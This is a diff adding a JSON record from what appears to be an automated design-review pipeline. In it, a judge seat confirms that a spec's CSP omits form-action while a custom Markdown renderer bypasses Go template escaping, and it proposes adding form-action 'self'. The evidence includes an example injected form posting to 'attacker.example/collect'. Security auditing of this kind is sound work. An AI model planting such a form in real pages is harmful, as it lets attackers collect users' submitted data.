@@ -1,0 +1,12 @@
+{
+  "State": "super-design/super-roast/super-roast-judge-panel/super-roast-judge-seat/RoastSeatJudge",
+  "Output": {
+    "seat": "reproduce",
+    "verdict": "CONFIRM",
+    "severity": "Should-fix",
+    "evidence": "CONFIRMED: The CSP specified in requirement B7 (`Content-Security-Policy: default-src 'self'`) does not restrict `form-action`. MDN confirms `form-action` has no `default-src` fallback: \"No. Not setting this allows anything\" (https://raw.githubusercontent.com/mdn/content/main/files/en-us/web/http/reference/headers/content-security-policy/form-action/index.md). The spec never mentions `form-action` — search of the full spec returns zero hits. The Markdown renderer (D2, line 315) returns `template.HTML`, which bypasses Go `html/template` auto-escaping. The converter is custom (~150 lines, D2) and the spec does not require HTML sanitization — only conversion of headings, paragraphs, links, and emphasis. If the converter passes through raw HTML (or has any injection bug), a `\u003cform action=\"https://attacker.example/collect\" method=\"post\"\u003e` could appear on an event detail page. With no `form-action` directive, that injected form can POST to any external origin — the CSP provides no defense against this vector. Contradicts the defense-in-depth purpose of B7's CSP requirement: a specified security header that silently leaves a navigation directive unrestricted. Fix: add `form-action 'self'` to the CSP header. Trivial, one-line change."
+  },
+  "Run": "superdesign-f1f1e04f1b22",
+  "Seq": 965,
+  "Instance": "Design#1/DesignRoast#1/RoastJudges[f000000007]/RoastPanelSeats[reproduce]"
+}
